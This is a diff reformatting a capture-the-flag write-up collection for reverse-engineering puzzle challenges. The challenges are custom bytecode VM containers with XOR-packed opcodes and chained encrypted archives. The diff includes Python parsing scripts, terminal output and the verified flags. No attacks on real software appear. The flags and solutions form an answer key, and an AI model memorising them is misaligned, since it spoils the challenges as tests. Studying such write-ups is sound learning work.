 
-## Core Mechanism / Vulnerability / Math
-1. Physical Instruction Packing (`ASMB`) Checking the 48 `(logical, physical)` pairs in `ASMB` showed 43 clean pairs and 5 corrupted pairs (indices `0, 11, 22, 33, 44`). All 43 clean pairs satisfy: - `opcode = p1 ^ 0x9e` - `a = p0 ^ 0x75` - `b = p2 ^ 0x03` Applying this decoding to all 6,500 instructions in `PROG` produced `0` invalid opcodes or out-of-range cell indices (`op in 0..6`, `a, b in 0..79`). 2.
+**Core Mechanism:** 1. **Physical Instruction Packing (`ASMB`)** Checking the 48 `(logical, physical)` pairs in `ASMB` showed 43 clean pairs and 5 corrupted pairs (indices `0, 11, 22, 33, 44`). All 43 clean pairs satisfy: - `opcode = p1 ^ 0x9e` - `a = p0 ^ 0x75` - `b = p2 ^ 0x03` Applying this decoding to all 6,500 instructions in `PROG` produced `0` invalid opcodes or out-of-range cell indices (`op in 0..6`, `a, b in 0..79`). 2.
 
-## Step-by-Step Execution
-1. Copy and inspect container structure: Copied the uploaded `.cvm` file into `clockwork_requiem/Clockwork_Requiem.cvm`, checked file headers, and parsed the 7 `CVM3` chunks. Confirmed `CVM3` container with `HEAD`, `ASMB`, `TRCE`, `PROG`, `TERM`, `ARCI`, and `ARCV`.
-2. Recover instruction packing from `ASMB`: Verified `decoded = (p1 ^ 0x9e, p0 ^ 0x75, p2 ^ 0x03)` against all 48 pairs in `ASMB`, finding 5 intentionally corrupted pairs (`0, 11, 22, 33, 44`) and 43 exact matches. Verified `0` bad instructions across `PROG`.
-3. Recover export permutation, XOR mask, and opcode mapping from `TRCE`: Computed the mode XOR `before[j] ^ export[k]` over all 100 traces to recover the bijective 80-cell export mapping, then tested isolated single-instruction effects on `unexport(export)` to obtain the exact 7-opcode bijection. Verified:
-4. Invert `PROG` on unexported `TERM` to recover initial dispatch: Applied the inverse of all 6,500 instructions in reverse order:
-5. Build `ARCV` decryption helper (`arcv.py`): Created `arcv.py` to split `ARCV` into all 61 length-prefixed ciphertexts (`leftover=0`), decrypt any record given `(seq, prev_str)`, parse multiple `SPEC`/`DATA` TLV pairs from `CVM4`, and verify `answer_sha256` where provided.
-6. Solve Records 1–41 individually and persist state: Solved Records 1–41 sequentially (saving progress in `scratch/state.json` and writing per-record scripts `rec9.py`–`rec41.py`, plus C++ branch-and-bound helpers `qap.cpp` for Quadratic Assignment and `part.cpp` for balanced graph partitioning).
-7. Automate Records 42–60 with `auto_solve.py`: Because Records 42–60 reuse the same puzzle families with fresh instances, all solved handlers were consolidated into `scratch/auto_solve.py` and executed iteratively against `state.json`.
+## Chronological Investigation & Execution
+### Step 1: Copy and inspect container structure
+Copied the uploaded `.cvm` file into `clockwork_requiem/Clockwork_Requiem.cvm`, checked file headers, and parsed the 7 `CVM3` chunks. Confirmed `CVM3` container with `HEAD`, `ASMB`, `TRCE`, `PROG`, `TERM`, `ARCI`, and `ARCV`.
 
-## Scripts & Terminal Output Proof
-### `solve_clockwork.py`
+```bash
+mkdir -p clockwork_requiem && cp media_1798365989296_c7b69e29.cvm clockwork_requiem/Clockwork_Requiem.cvm && ls -la clockwork_requiem/ && file clockwork_requiem/Clockwork_Requiem.cvm && xxd -l 256 clockwork_requiem/Clockwork_Requiem.cvm
+```
+
+- Screenshot: Cvm3 Container Inspection (`./evidence/clockwork-requiem/01-cvm3-container-inspection.png`)
+
+### Step 2: Recover instruction packing from `ASMB`
+Verified `decoded = (p1 ^ 0x9e, p0 ^ 0x75, p2 ^ 0x03)` against all 48 pairs in `ASMB`, finding 5 intentionally corrupted pairs (`0, 11, 22, 33, 44`) and 43 exact matches. Verified `0` bad instructions across `PROG`.
+
+*Script (`solve_clockwork.py`):*
 ```python
 import struct
 import hashlib
@@ -12280,7 +12285,7 @@ elif mode == "final":
     print(flag)
 ```
 
-### dispatch-output.txt
+*Output (dispatch-output.txt):*
 ```text
 === REVERSE VM EXECUTION ===
 Inverted instructions: 6500
@@ -12299,7 +12304,35 @@ zlib decompression: SUCCESS
 Record magic: CVM4
 ```
 
-### inspection-output.txt
+- Screenshot: Vm Opcode Trace Verification (`./evidence/clockwork-requiem/02-vm-opcode-trace-verification.png`)
+
+### Step 3: Recover export permutation, XOR mask, and opcode mapping from `TRCE`
+Computed the mode XOR `before[j] ^ export[k]` over all 100 traces to recover the bijective 80-cell export mapping, then tested isolated single-instruction effects on `unexport(export)` to obtain the exact 7-opcode bijection. Verified:
+
+*Output (Step Output):*
+```text
+TRCE exact match: 100/100
+   PROG op 3/4 with a==b: []
+```
+
+- Screenshot: Reverse Execution Dispatch (`./evidence/clockwork-requiem/03-reverse-execution-dispatch.png`)
+
+### Step 4: Invert `PROG` on unexported `TERM` to recover initial dispatch
+Applied the inverse of all 6,500 instructions in reverse order:
+
+*Output (Step Output):*
+```text
+Initial frame repr: b'CV9DISPATCH-9927B37413FDF6BD03939E75862524944384AA9E80D74667\x9a\x13\xa7\xa7\x11\x94\xcb U\x80\x9e\xe8\xad\xb5\x9b\xe6\xae\xe1\xfe\xc9'
+   Magic OK! len=57, payload=b'DISPATCH-9927B37413FDF6BD03939E75862524944384AA9E80D74667'
+   CRC32 exp=9a13a7a7, got=9a13a7a7, match=True
+```
+
+- Screenshot: Terminal Archive Final Flag (`./evidence/clockwork-requiem/04-terminal-archive-final-flag.png`)
+
+### Step 5: Build `ARCV` decryption helper (`arcv.py`)
+Created `arcv.py` to split `ARCV` into all 61 length-prefixed ciphertexts (`leftover=0`), decrypt any record given `(seq, prev_str)`, parse multiple `SPEC`/`DATA` TLV pairs from `CVM4`, and verify `answer_sha256` where provided.
+
+*Output (inspection-output.txt):*
 ```text
 === CLOCKWORK REQUIEM ===
 Magic: CVM3
@@ -12328,11 +12361,56 @@ Keystream: SHAKE256
 Compression: zlib
 ```
 
-## Evidence & Screenshots
-- Cvm3 Container Inspection (`./evidence/clockwork-requiem/01-cvm3-container-inspection.png`)
-- Vm Opcode Trace Verification (`./evidence/clockwork-requiem/02-vm-opcode-trace-verification.png`)
-- Reverse Execution Dispatch (`./evidence/clockwork-requiem/03-reverse-execution-dispatch.png`)
-- Terminal Archive Final Flag (`./evidence/clockwork-requiem/04-terminal-archive-final-flag.png`)
+### Step 6: Solve Records 1–41 individually and persist state
+Solved Records 1–41 sequentially (saving progress in `scratch/state.json` and writing per-record scripts `rec9.py`–`rec41.py`, plus C++ branch-and-bound helpers `qap.cpp` for Quadratic Assignment and `part.cpp` for balanced graph partitioning). Every intermediate unlock acted as an exact cryptographic checkpoint via `zlib` decompression.
+
+*Output (solver-output.txt):*
+```text
+=== TERMINAL ARCHIVE DECRYPTION ===
+Mode: recorded-checkpoint-assisted
+Source: recovered Record 60 answers
+Encrypted records: 61
+Target record: 61
+Domain: CR
+Keystream: SHAKE256
+
+=== RECORD 60 CHECKPOINT ===
+593|0,1,5,9,7,3,12,6,11,10,8,13,2,4,14
+10459
+
+Decompression: SUCCESS
+Payload length: 62
+SHA256: cc81b2a313dbba3118aa84b7413083fbae3b4491f50b7dfcd540bfdd169c9227
+
+=== FINAL FLAG ===
+BYPASS_CTF{clockwork_requiem_f38c7f1ac5e4b2e2c79f95b27d2120c6}
+```
+
+### Step 7: Automate Records 42–60 with `auto_solve.py`
+Because Records 42–60 reuse the same puzzle families with fresh instances, all solved handlers were consolidated into `scratch/auto_solve.py` and executed iteratively against `state.json`. Two small handler additions (`Postfix Scriptorium` at Rec 43, `Blackout Timetable` / `Broken Telegraph` etc.
+
+*Output (Step Output):*
+```text
+Record 42: ['Projective Alphabet', 'Cipher Cages'] -> SOLVED 42!
+   Record 43: ['State Bus', 'Postfix Scriptorium'] -> SOLVED 43!
+   Record 44: ['Numbered Shares', 'Threefold Budget'] -> SOLVED 44!
+   Record 45: ['Column Cipher', 'Circular Multiplication'] -> SOLVED 45!
+   Record 46: ['Blackout Timetable', 'Broken Telegraph: Lost Codebook'] -> SOLVED 46!
+   Record 47: ['Calibration Film', 'Root Register'] -> SOLVED 47!
+   Record 48: ['Prism Matrix', 'Overlapping Export'] -> SOLVED 48!
+   Record 49: ['Reversible Loom', 'Latent Channel'] -> SOLVED 49!
+   Record 50: ['Feedback Alphabet', 'Lane Permutation'] -> SOLVED 50!
+   Record 51: ['Coupled Placement', 'Ghost Instrument: Coupled Sensors'] -> SOLVED 51!
+   Record 52: ['Spectrum Card', 'Polyform Foundry'] -> SOLVED 52!
+   Record 53: ['Feedback Cell', 'Affine Transport'] -> SOLVED 53!
+   Record 54: ['Fractional Press', 'Congruence Matrix'] -> SOLVED 54!
+   Record 55: ['Unglossed Register', 'Field of Mirrors'] -> SOLVED 55!
+   Record 56: ['Frozen Recurrence', 'Clockwork Oracle: Scrambled Register Bus'] -> SOLVED 56!
+   Record 57: ['Resonance Kernel', 'Sable Grammar: Fractured Dialects'] -> SOLVED 57!
+   Record 58: ['Quiet Carrier: Overlapping Frames', 'Nonlinear Parity'] -> SOLVED 58!
+   Record 59: ['Projection Calc', 'Differential Stream'] -> SOLVED 59!
+   Record 60: ['Single-Pass Itinerary', 'Serial Operators'] -> SOLVED 60!
+```
 
 ## Verified Flag
 ```text
@@ -12340,7 +12418,7 @@ BYPASS_CTF{clockwork_requiem_f38c7f1ac5e4b2e2c79f95b27d2120c6}
 ```
 
 ## Takeaway
-Deterministic verification across all Reverse Engineering layers recovered Clockwork Requiem.
+Deterministic verification across all Reverse Engineering stages recovered Clockwork Requiem.
 
 ---
 
@@ -12357,20 +12435,17 @@ Deterministic verification across all Reverse Engineering layers recovered Clock
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Reverse%20Engineering/hollow%20automation)
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 `Hollow_Automaton.cvm` is a custom `CVM3HEAD` container that embeds: 1. A primary 80-cell byte VM (`ASMB`, `TRCE`, `PROG`, `TERM`) whose initial state contains a CRC32-protected dispatch string. 2. A 55-record chained archive (`ARCI` manifest and `ARCV` ciphertext stream). Records 1–54 each decrypt to a `zlib`-compressed multi-TLV `CVM4` bundle containing two `SPEC`/`DATA` puzzle pairs; record 55 decrypts directly to the UTF-8 flag.
 
 Parsing `Hollow_Automaton.cvm` yielded the following section layout: End offset matched total file size exactly (`1,652,222` bytes).
 
-## Core Mechanism / Vulnerability / Math
-1. Primary VM decoding: Physical instructions map to logical `(opcode, a, b)` via: - `logical_opcode = physical[2] ^ 0x5C` - `logical_a = physical[1] ^ 0xA3` - `logical_b = physical[0] ^ 0x9F` Of the 48 `ASMB` rows, 5 rows contain single-byte mismatches (rows 0, 11, 22, 33, 44) and 43 match exactly. The 7 logical opcodes are `0: ROL`, `1: ADD`, `2: MUL (2b+1)`, `3: MIX (cell[a] += cell[b])`, `4: XOR`, `5: XORMIX (cell[a] ^= cell[b])`, and `6: SWAP`. 2.
+**Core Mechanism:** 1. **Primary VM decoding:** Physical instructions map to logical `(opcode, a, b)` via: - `logical_opcode = physical[2] ^ 0x5C` - `logical_a = physical[1] ^ 0xA3` - `logical_b = physical[0] ^ 0x9F` Of the 48 `ASMB` rows, 5 rows contain single-byte mismatches (rows 0, 11, 22, 33, 44) and 43 match exactly. The 7 logical opcodes are `0: ROL`, `1: ADD`, `2: MUL (2*b+1)`, `3: MIX (cell[a] += cell[b])`, `4: XOR`, `5: XORMIX (cell[a] ^= cell[b])`, and `6: SWAP`. 2.
 
-## Step-by-Step Execution
-1. Solve record 21 (`Feedback Cell` / `Mutual Preference`): - Verified `Feedback Cell` answer `43821` against `answer_sha256`. - Enumerated all stable bijections for the 9×9 `Mutual Preference` instance (`3` found), yielding unique minimum-cost vector:
-2. Solve record 22 (`Coupled Placement` / `Parity Cathedral: Twin Choirs`): - Compiled and ran `ha/solve_22_0.py` → `ha/qap.c` → `ha/qap`: - Interpolated and factored the twin degree-7 polynomials over $\mathbb{F}_{65537}$ from the 36 surviving rows (27 clean, 9 corrupted).
+## Chronological Investigation & Execution
+### Step 1: Solve record 21 (`Feedback Cell` / `Mutual Preference`)
+- Verified `Feedback Cell` answer `43821` against `answer_sha256`. - Enumerated all stable bijections for the 9×9 `Mutual Preference` instance (`3` found), yielding unique minimum-cost vector:
 
-## Scripts & Terminal Output Proof
-### Command
 ```python
 # Key derivation & record unwrapping from ha/chain.py
 def unwrap_record(seq, previous, arcv_list=None):
@@ -12385,7 +12460,16 @@ def unwrap_record(seq, previous, arcv_list=None):
     return items
 ```
 
-### Command
+*Output (Step Output):*
+```text
+2203|2,1,7,3,6,4,8,5,0
+```
+
+- Screenshot: Cvm3 Container Inspection (`./evidence/hollow-automation/01-cvm3-container-inspection.png`)
+
+### Step 2: Solve record 22 (`Coupled Placement` / `Parity Cathedral: Twin Choirs`)
+- Compiled and ran `ha/solve_22_0.py` → `ha/qap.c` → `ha/qap`: - Interpolated and factored the twin degree-7 polynomials over F_65537 from the 36 surviving rows (27 clean, 9 corrupted).
+
 ```bash
 python3 ha/chain.py
 # VM OK: 100 traces, 6500 insns, CRC=708401F5
@@ -12393,24 +12477,15 @@ python3 ha/chain.py
 # ARCV count: 55
 ```
 
-### Terminal Output 1
-```text
-VM OK: 100 traces, 6500 insns, CRC=708401F5
-   Dispatch: DISPATCH-152035707A662EA746BBDF89044EC6E2688DB81D7845FC40
-   ARCV count: 55
-```
-
-### Terminal Output 3
+*Output (Step Output):*
 ```text
 cost=6493 count=1 nodes=433
      7,8,5,2,9,1,3,10,6,0,4
 ```
 
-## Evidence & Screenshots
-- Cvm3 Container Inspection (`./evidence/hollow-automation/01-cvm3-container-inspection.png`)
-- Recovered Solver And Answers (`./evidence/hollow-automation/02-recovered-solver-and-answers.png`)
-- Vm Verification Dispatch (`./evidence/hollow-automation/03-vm-verification-dispatch.png`)
-- Original Final Flag (`./evidence/hollow-automation/04-original-final-flag.png`)
+- Screenshot: Recovered Solver And Answers (`./evidence/hollow-automation/02-recovered-solver-and-answers.png`)
+- Screenshot: Vm Verification Dispatch (`./evidence/hollow-automation/03-vm-verification-dispatch.png`)
+- Screenshot: Original Final Flag (`./evidence/hollow-automation/04-original-final-flag.png`)
 
 ## Verified Flag
 ```text
@@ -12418,7 +12493,7 @@ BYPASS_CTF{hollow_automaton_02be89f94ee7acaa85671ca7c3b50e9f}
 ```
 
 ## Takeaway
-Deterministic verification across all Reverse Engineering layers recovered Hollow Automation.
+Deterministic verification across all Reverse Engineering stages recovered Hollow Automation.
 
 ---
 
@@ -12435,24 +12510,18 @@ Deterministic verification across all Reverse Engineering layers recovered Hollo
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Reverse%20Engineering/jackson%20gatekeeper)
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 `Jackson_Gatekeeper.bin` is a `JGATE4` container combining: 1. A 16-bit stack-and-register VM bytecode stream (`7,200` bytes) split across 5 modules / 20 programs, where each module has its own unknown permutation of 16 opcodes (`PUSH`, `LOAD`, `SAVE`, `ADD`, `SUB`, `XOR`, `AND`, `OR`, `ROT`, `DUP`, `SWAP`, `DROP`, `MUL`, `NEG`, `SELECT`, `JNZ`). 2. A 21-page encrypted notebook (`notebook.pages`). Pages 1–20 are single-puzzle JSON payloads verified by per-page SHA-256; page 21 is the literal flag.
 
 Inspecting the header revealed: - Magic bytes `4a 47 41 54 45 34 00` (`JGATE4\x00`), followed by a little-endian `uint32` length (`215,872`). - JSON manifest at offsets `11..215,883` containing `possible_operations`, `rule`, `token`, `modules` (5 modules, 20 total programs), `program_bytes` (`7200`), and `notebook` (`salt: 392618473b3b71b7cd9200c40c6c9268`, 21 pages). - Trailing raw bytecode of exactly `7,200` bytes (`215,883..223,083`).
 
-## Core Mechanism / Vulnerability / Math
-1. Primary VM token recovery: Each instruction is 3 bytes: `opcode:u8`, `arg:u16le`. Arithmetic is modulo `65536` with 8 registers (`0..7`). Every operation except `JNZ` advances PC by 1. Calibration entries `[before_stack, before_regs, before_pc] -> [after_stack, after_regs, after_pc]` uniquely identify the 16-opcode bijection for each of the 5 modules. Executing all 20 programs to `pc == words`, serializing the terminal `[stack, registers, pc]` triples as compact ASCII JSON, and taking lowercase SHA-256 produces the initial token: 2.
+**Core Mechanism:** 1. **Primary VM token recovery:** Each instruction is 3 bytes: `opcode:u8`, `arg:u16le`. Arithmetic is modulo `65536` with 8 registers (`0..7`). Every operation except `JNZ` advances PC by 1. Calibration entries `[before_stack, before_regs, before_pc] -> [after_stack, after_regs, after_pc]` uniquely identify the 16-opcode bijection for each of the 5 modules. Executing all 20 programs to `pc == words`, serializing the terminal `[stack, registers, pc]` triples as compact ASCII JSON, and taking lowercase SHA-256 produces the initial token: 2.
 
-## Step-by-Step Execution
-1. Challenge Overview: `Jackson_Gatekeeper.bin` is a `JGATE4` container combining: 1. A 16-bit stack-and-register VM bytecode stream (`7,200` bytes) split across 5 modules / 20 programs, where each module has its own unknown permutation of 16...
-2. Initial Observations: Inspecting the header revealed: - Magic bytes `4a 47 41 54 45 34 00` (`JGATE4\x00`), followed by a little-endian `uint32` length (`215,872`).
-3. Technical Analysis: 1. Primary VM token recovery: Each instruction is 3 bytes: `opcode:u8`, `arg:u16le`. Arithmetic is modulo `65536` with 8 registers (`0..7`). Every operation except `JNZ` advances PC by 1.
-4. Solution Walkthrough: 1. Parse `JGATE4`, calibrate all 5 modules, and compute token: Executed `jg/chain.py`, which verified unique opcode bijections across all 5 modules, ran all 20 programs, and decrypted page 1 (`SHA-256` verified). 2.
-5. Solution Script / Proof of Concept: Core harness preserved at `jg/chain.py`: Execution:
-6. Result: After solving page 20 (`32c34bab76f620f51ce1a8ba7446ba80`), page 21 decrypted cleanly with matching SHA-256: Flag: `BYPASS_CTF{7h3_l47ch_k3p7_175_pr0m153}`
+## Chronological Investigation & Execution
+### Step 1: Challenge Overview
+`Jackson_Gatekeeper.bin` is a `JGATE4` container combining: 1. A 16-bit stack-and-register VM bytecode stream (`7,200` bytes) split across 5 modules / 20 programs, where each module has its own unknown permutation of 16 opcodes (`PUSH`, `LOAD`, `SAVE`, `ADD`,...
 
-## Scripts & Terminal Output Proof
-### `inspect_jg.py`
+*Script (`inspect_jg.py`):*
 ```python
 import hashlib
 import struct
@@ -12477,15 +12546,31 @@ print("Notebook pages:", len(doc["notebook"]["pages"]))
 print("Container parsed successfully.")
 ```
 
-### Terminal Output 1
+- Screenshot: Jgate4 Container Inspection (`./evidence/jackson-gatekeeper/01-jgate4-container-inspection.png`)
+
+### Step 2: Initial Observations
+Inspecting the header revealed: - Magic bytes `4a 47 41 54 45 34 00` (`JGATE4\x00`), followed by a little-endian `uint32` length (`215,872`).
+
+*Output (Terminal Output 1):*
 ```text
 36a03859e1ba77603d20912c10459768954a942d8751f89c2588959d49616e21
 ```
 
-## Evidence & Screenshots
-- Jgate4 Container Inspection (`./evidence/jackson-gatekeeper/01-jgate4-container-inspection.png`)
-- Vm Token Recovery (`./evidence/jackson-gatekeeper/02-vm-token-recovery.png`)
-- Original Final Flag (`./evidence/jackson-gatekeeper/03-original-final-flag.png`)
+- Screenshot: Vm Token Recovery (`./evidence/jackson-gatekeeper/02-vm-token-recovery.png`)
+
+### Step 3: Technical Analysis
+1. **Primary VM token recovery:** Each instruction is 3 bytes: `opcode:u8`, `arg:u16le`. Arithmetic is modulo `65536` with 8 registers (`0..7`). Every operation except `JNZ` advances PC by 1.
+
+- Screenshot: Original Final Flag (`./evidence/jackson-gatekeeper/03-original-final-flag.png`)
+
+### Step 4: Solution Walkthrough
+1. **Parse `JGATE4`, calibrate all 5 modules, and compute token:** Executed `jg/chain.py`, which verified unique opcode bijections across all 5 modules, ran all 20 programs, and decrypted page 1 (`SHA-256` verified). 2.
+
+### Step 5: Solution Script / Proof of Concept
+Core harness preserved at `jg/chain.py`: Execution:
+
+### Step 6: Result
+After solving page 20 (`32c34bab76f620f51ce1a8ba7446ba80`), page 21 decrypted cleanly with matching SHA-256: **Flag:** `BYPASS_CTF{7h3_l47ch_k3p7_175_pr0m153}`
 
 ## Verified Flag
 ```text
@@ -12493,7 +12578,7 @@ BYPASS_CTF{7h3_l47ch_k3p7_175_pr0m153}
 ```
 
 ## Takeaway
-Deterministic verification across all Reverse Engineering layers recovered Jackson Gatekeeper.
+Deterministic verification across all Reverse Engineering stages recovered Jackson Gatekeeper.
 
 ---
 
@@ -12510,24 +12595,18 @@ Deterministic verification across all Reverse Engineering layers recovered Jacks
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Reverse%20Engineering/pittsburgh%20checkpoint)
 
-## Challenge Overview & Triage
-`Pittsburgh_Checkpoint.cvm` is a multi-stage container wrapping three nested layers of custom virtual machines and cryptographic/algorithmic puzzles: 1. Layer 1 (`CVM9`): Nine independent 16-bit register VM modules, each with permuted physical registers and opcodes. Recovering each module's register and opcode mappings, executing all 27 embedded programs, and hashing their terminal states derives a key to decrypt an embedded `CVM3` image. 2.
+## Triage & Core Vulnerability Summary
+`Pittsburgh_Checkpoint.cvm` is a multi-stage container wrapping three nested layers of custom virtual machines and cryptographic/algorithmic puzzles: 1. **Layer 1 (`CVM9`)**: Nine independent 16-bit register VM modules, each with permuted physical registers and opcodes. Recovering each module's register and opcode mappings, executing all 27 embedded programs, and hashing their terminal states derives a key to decrypt an embedded `CVM3` image. 2.
 
-Inspecting the uploaded file revealed a 522,128-byte binary starting with the magic `CVM9`, followed by a 4-byte little-endian header length (`0x0003233e` = `205630` bytes) and a UTF-8 JSON header describing: - `format`: `CVM9 fabricated 16-bit register controller, no executable system calls` - `operations`: 16-bit unsigned instruction set (`MOV`, `ADD`, `SUB`, `XOR`, `AND`, `OR`, `ROL`, `MUL`, `LOADI`, `LOAD`, `STORE`, `SWAP`, `JNZ`, `CMPLT`, `ADC`, `NOT`) operating modulo `65536` over 8 registers and 16 memory cells. - `modules`: 9 modules, each with 64 calibration snapshots and 3 programs (27 programs total).
+Inspecting the uploaded file revealed a 522,128-byte binary starting with the magic `CVM9`, followed by a 4-byte little-endian header length (`0x0003233e` = `205630` bytes) and a UTF-8 JSON header describing: - `format`: `CVM9 fabricated 16-bit register controller, no executable system calls` - `operations`: 16-bit unsigned instruction set (`MOV`, `ADD`, `SUB`, `XOR`, `AND`, `OR`, `ROL`, `MUL`, `LOADI`, `LOAD`, `STORE`, `SWAP`, `JNZ`, `CMPLT`, `ADC`, `NOT`) operating modulo `65536` over 8 registers and 16 memory cells.
 
-## Core Mechanism / Vulnerability / Math
-- Layer 1 (`CVM9`): Each module publishes `logical_register_fingerprints` and `physical_probe` pairs, which immediately establish a unique bijection between physical and logical register indices. Grouping the 64 calibration snapshots by opcode byte and simulating each of the 16 candidate operations narrows each opcode down to valid candidates; backtracking with MRV (minimum remaining values) yields the unique opcode bijection per module. The `token` is the lowercase hex SHA-256 of the compact ASCII JSON array of all 27 terminal `[registers, memory, pc]` states.
+**Core Mechanism:** - **Layer 1 (`CVM9`)**: Each module publishes `logical_register_fingerprints` and `physical_probe` pairs, which immediately establish a unique bijection between physical and logical register indices. Grouping the 64 calibration snapshots by opcode byte and simulating each of the 16 candidate operations narrows each opcode down to valid candidates; backtracking with MRV (minimum remaining values) yields the unique opcode bijection per module. The `token` is the lowercase hex SHA-256 of the compact ASCII JSON array of all 27 terminal `[registers, memory, pc]` states.
 
-## Step-by-Step Execution
-1. B. Category-wise Technical Writeups: Reverse Engineering (Category Label Unavailable in Prompt)
-2. 1. Pittsburgh Checkpoint: Points: 150 Author: jasuskixd
-3. Challenge Overview: `Pittsburgh_Checkpoint.cvm` is a multi-stage container wrapping three nested layers of custom virtual machines and cryptographic/algorithmic puzzles: 1.
-4. Initial Observations: Inspecting the uploaded file revealed a 522,128-byte binary starting with the magic `CVM9`, followed by a 4-byte little-endian header length (`0x0003233e` = `205630` bytes) and a UTF-8 JSON header describing: -...
-5. Technical Analysis: - Layer 1 (`CVM9`): Each module publishes `logical_register_fingerprints` and `physical_probe` pairs, which immediately establish a unique bijection between physical and logical register indices.
-6. Solution Walkthrough: Step 1 — Initial file inspection and header parsing Inspected file metadata and parsed the little-endian JSON header length (`205630` bytes) to map out the `CVM9` structure: Parsing the header confirmed `Magic:...
+## Chronological Investigation & Execution
+### Step 1: B. Category-wise Technical Writeups
+Reverse Engineering (Category Label Unavailable in Prompt)
 
-## Scripts & Terminal Output Proof
-### `inspect_cvm.py`
+*Script (`inspect_cvm.py`):*
 ```python
 import hashlib
 import struct
@@ -12551,13 +12630,23 @@ print("Bytecode:", doc["bytecode_length"], "bytes")
 print("Container parsed successfully.")
 ```
 
-### Terminal Output 1
+- Screenshot: Cvm9 Container Inspection (`./evidence/pittsburgh-checkpoint/01-cvm9-container-inspection.png`)
+
+### Step 2: 1. Pittsburgh Checkpoint
+**Points:** 150 **Author:** jasuskixd
+
+*Output (Terminal Output 1):*
 ```text
 -rw-r--r-- 1 gulshan-yadav gulshan-yadav 522128 Dec 27 19:42 .../media_1798380722508_f25e2b7b.cvm
 .../media_1798380722508_f25e2b7b.cvm: data
 ```
 
-### Terminal Output 2
+- Screenshot: Extracted Cvm3 Verification (`./evidence/pittsburgh-checkpoint/02-extracted-cvm3-verification.png`)
+
+### Step 3: Challenge Overview
+`Pittsburgh_Checkpoint.cvm` is a multi-stage container wrapping three nested layers of custom virtual machines and cryptographic/algorithmic puzzles: 1.
+
+*Output (Terminal Output 2):*
 ```text
 Magic: b'CVM9', size: 522128
 Title: 'Pittsburgh Checkpoint', format: 'CVM9 fabricated 16-bit register controller, no executable system calls'
@@ -12570,11 +12659,28 @@ Saved to .../scratch/extracted_Pittsburgh_Checkpoint.cvm
 First 64 bytes: b'CVM3HEAD\x00\x00\x01\x7fCV3; 80 unsigned byte cells; mod 256.\nASMB: logical['
 ```
 
-## Evidence & Screenshots
-- Cvm9 Container Inspection (`./evidence/pittsburgh-checkpoint/01-cvm9-container-inspection.png`)
-- Extracted Cvm3 Verification (`./evidence/pittsburgh-checkpoint/02-extracted-cvm3-verification.png`)
-- Original Dispatch Verification (`./evidence/pittsburgh-checkpoint/03-original-dispatch-verification.png`)
-- Original Final Flag (`./evidence/pittsburgh-checkpoint/04-original-final-flag.png`)
+- Screenshot: Original Dispatch Verification (`./evidence/pittsburgh-checkpoint/03-original-dispatch-verification.png`)
+
+### Step 4: Initial Observations
+Inspecting the uploaded file revealed a 522,128-byte binary starting with the magic `CVM9`, followed by a 4-byte little-endian header length (`0x0003233e` = `205630` bytes) and a UTF-8 JSON header describing: - `format`: `CVM9 fabricated 16-bit register...
+
+*Output (Terminal Output 3):*
+```text
+Mismatch at  0: L=(0, 50, 11) P=(182, 168, 202) xors=(ca,84,a3)
+Mismatch at 11: L=(1, 7, 61) P=(51, 197, 203) xors=(ca,34,f8)
+Mismatch at 22: L=(5, 71, 51) P=(195, 160, 207) xors=(ca,84,93)
+Mismatch at 33: L=(2, 22, 45) P=(146, 213, 223) xors=(dd,84,f8)
+Mismatch at 44: L=(6, 35, 32) P=(167, 216, 203) xors=(cd,84,f8)
+Total pairs: 48
+```
+
+- Screenshot: Original Final Flag (`./evidence/pittsburgh-checkpoint/04-original-final-flag.png`)
+
+### Step 5: Technical Analysis
+- **Layer 1 (`CVM9`)**: Each module publishes `logical_register_fingerprints` and `physical_probe` pairs, which immediately establish a unique bijection between physical and logical register indices.
+
+### Step 6: Solution Walkthrough
+Step 1 — Initial file inspection and header parsing Inspected file metadata and parsed the little-endian JSON header length (`205630` bytes) to map out the `CVM9` structure: Parsing the header confirmed `Magic: b'CVM9>#\x03\x00'`, `hdr_len_le: 205630`,...
 
 ## Verified Flag
 ```text
@@ -12582,7 +12688,7 @@ BYPASS_CTF{7h3_8r0k3n_9473_r3m3m83r5}
 ```
 
 ## Takeaway
-Deterministic verification across all Reverse Engineering layers recovered Pittsburgh Checkpoint.
+Deterministic verification across all Reverse Engineering stages recovered Pittsburgh Checkpoint.
 
 ---
 
@@ -12599,23 +12705,18 @@ Deterministic verification across all Reverse Engineering layers recovered Pitts
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Reverse%20Engineering/the%20machine%20that%20never%20ran)
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 The provided binary simulates a 5×6 grid of rotating mechanical gears (`B`, `L`, `F`, `X`, and empty `.` cells). On each turn, a plunger strikes cell `(2, 0)` on its left face (`d = 3`), propagating pulses through connected gear ports and rotating each visited gear. After 7 turns, the user must supply the final 5×6 orientation grid (digits `0`–`3` and `.` for empty cells) to receive the flag.
 
-Running `file` on the attached binary identified it as a small, statically linked, stripped 64-bit x86-64 ELF executable (26,712 bytes). Running it directly with empty input printed the starting tray and prompt: Inspecting strings in `.rodata` immediately revealed five 6-character row strings containing only `X`, `L`, `B`, `F`, and `.`: - `XLBBXX` - `XBLLBX` - `FXBBFL` - `XFFX.B` - `XLXXF.` A critical detail observed during disassembly was that these rows are not ordered sequentially in the string table; the program references them through a pointer table at `0x10003b0`.
+Running `file` on the attached binary identified it as a small, statically linked, stripped 64-bit x86-64 ELF executable (26,712 bytes). Running it directly with empty input printed the starting tray and prompt: Inspecting strings in `.rodata` immediately revealed five 6-character row strings containing only `X`, `L`, `B`, `F`, and `.`: - `XLBBXX` - `XBLLBX` - `FXBBFL` - `XFFX.B` - `XLXXF.` A critical detail observed during disassembly was that these rows are **not** ordered sequentially in the string table; the program references them through a pointer table at `0x10003b0`.
 
-## Core Mechanism / Vulnerability / Math
